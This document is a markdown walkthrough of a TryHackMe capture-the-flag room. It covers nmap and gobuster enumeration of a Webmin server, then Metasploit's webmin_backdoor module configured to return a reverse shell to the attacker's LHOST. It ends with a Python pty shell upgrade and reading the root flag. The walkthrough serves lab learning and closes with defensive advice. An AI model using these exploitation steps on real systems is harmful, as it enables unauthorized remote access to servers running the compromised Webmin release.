@@ -1,0 +1,115 @@
+# TryHackMe — Source 
+
+> ** Legal & Ethical Notice:**
+> This walkthrough is for educational purposes **only** — intended for legal environments like CTFs, labs, or with explicit permission from the system owner.
+> Unauthorized exploitation of systems is illegal and unethical.
+
+## Objective
+
+Enumerate and root the box, identify the source of the disruption, and exploit it to gain control of the system.
+Target service: **Webmin** — a web-based system administration tool.
+
+## Step 1 — Target Information
+
+Example from the challenge:
+
+* **IP**: `IP`
+* **DNS**: `source.thm`
+
+## Step 2 — Initial Port Scan
+
+We start with an aggressive `nmap` scan:
+nmap -sV -sC -A <IP>
+**Findings:**
+
+* Port **22** → SSH
+* Port **10000** → Webmin (default HTTPS port)
+
+We can try accessing:
+https://<IP>:10000
+
+## Step 3 — Directory Enumeration (Optional)
+
+Tried with `gobuster`:
+gobuster dir -u https://<IP>:10000 -w /usr/share/wordlists/dirb/common.txt
+
+**Result:** No useful directories discovered.
+
+## Step 4 — Vulnerability Search
+
+Checking **Metasploit** for Webmin vulnerabilities:
+search webmin
+
+The relevant module:
+exploit/linux/http/webmin_backdoor
+
+This is tied to a known supply chain compromise in Webmin.
+
+## Step 5 — Metasploit Exploit Setup
+
+Inside `msfconsole`:
+use exploit/linux/http/webmin_backdoor
+set RHOSTS 10.10.38.68      # Target IP
+set RPORT 10000              # Webmin port
+set LHOST <Your_VPN_IP>      # Your machine's IP in the TryHackMe network
+set LPORT 4444               # Or another free port
+set SSL true                 # Webmin uses HTTPS
+exploit
+
+## Common Issue — Port Binding Error
+
+If you see:
+Handler failed to bind to <IP>:4444
+The address is already in use or unavailable
+
+**Cause:** Another process is already using port `4444`, or you lack permission.
+
+**Fix Options:**
+
+1. **Check what’s using it:**
+   sudo lsof -i :4444
+   netstat -tulnp | grep 4444
+   sudo kill -9 <PID>
+
+2. **Use a different port:**
+   set LPORT 5555
+
+3. **Ensure LHOST is correct:**
+
+   * On TryHackMe, run:
+     ip a
+
+     Use the `tun0` or AttackBox IP.
+
+4. **Match SSL & RPORT:**
+
+   * If `SSL true`, `RPORT` must be `10000` (default Webmin HTTPS).
+
+
+## Step 6 — Getting a Stable Shell
+
+Once exploited, we upgrade the shell:
+echo "import pty; pty.spawn('/bin/bash')" > /tmp/upgrade.py
+python /tmp/upgrade.py
+
+Now you have a fully interactive shell.
+
+##  Step 7 — Capture the Flags
+
+Find and read:
+cat /home/<user>/user.txt
+cat /root/root.txt
+
+## Summary
+
+* **Enumeration** revealed Webmin on port 10000.
+* **Metasploit** `webmin_backdoor` exploit was used.
+* Fixed port binding errors by checking processes or changing `LPORT`.
+* Stabilized shell using Python `pty.spawn`.
+* Captured `user.txt` and `root.txt`.
+
+## Defensive Takeaways
+
+* Always verify software downloads (supply chain compromise prevention).
+* Restrict admin panels like Webmin to trusted IP ranges.
+* Keep Webmin updated to patch known vulnerabilities.
